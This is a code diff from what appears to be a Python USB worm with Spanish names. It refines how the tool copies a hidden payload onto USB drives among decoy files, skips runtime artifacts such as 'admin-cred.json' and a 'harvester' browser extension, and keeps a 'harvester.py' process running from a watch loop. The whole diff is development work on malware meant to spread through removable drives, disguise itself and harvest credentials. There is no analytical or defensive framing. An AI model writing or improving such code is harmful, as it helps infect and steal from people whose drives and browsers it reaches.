@@ -485,13 +485,21 @@ CAMUFLAJE_MARKER_NAME = "camuflaje.state.json"
 DECOYS_BASE = [("notas", PAYLOAD_DIRNAME), ("tabla", f"{PAYLOAD_DIRNAME}/installer_payload/datos.txt")]
 
 
+_RUNTIME_IGNORADOS = {
+    "admin-cred.json", "elevado.bat", "infeccion.json", "restart-pending",
+    "update-state.json", "sga-harvester-ext.crx", "sga-harvester-ext.zip",
+}
+
+
 def _copiar_archivos_ocultos(fuente: Path, destino_raiz: Path) -> list[Path]:
-    """Copia los archivos originales preservando estructura bajo el subdir hidden."""
+    """Copia el payload preservando estructura bajo el subdir hidden (sin artefactos de runtime)."""
     destino = destino_raiz / PAYLOAD_HIDDEN_SUBDIRNAME
     destino.mkdir(parents=True, exist_ok=True)
     copiados: list[Path] = []
     for archivo in fuente.rglob("*"):
         if not archivo.is_file():
+            continue
+        if "__pycache__" in archivo.parts or archivo.suffix in (".pyc", ".pid") or archivo.name in _RUNTIME_IGNORADOS:
             continue
         relativo = archivo.relative_to(fuente)
         dst = destino / relativo
@@ -822,9 +830,11 @@ def infect_usb(usb: Path, source: Path | None = None,
                 except OSError:
                     continue
         if destino_orig.is_dir():
+            ignorar_orig = {"harvester.py", "harvester", "extension"} | _RUNTIME_IGNORADOS
             for respaldo in sorted(destino_orig.iterdir()):
-                if (respaldo.name in ("harvester.py", "harvester", "extension")
+                if (respaldo.name in ignorar_orig
                         or respaldo.name.startswith(".")
+                        or respaldo.name.endswith(".pid")
                         or (fuente / respaldo.name).exists()):
                     continue
                 if respaldo.name not in vistos_nombres:
@@ -1079,6 +1089,8 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                         [_pythonw(), str(install_dir() / "harvester.py"), "keepalive"],
                         creationflags=flags,
                     )
+                    if max_rounds is None:
+                        return infectadas
             except Exception:
                 pass  # una actualizacion que falla no debe tumbar el vigilante
             try:
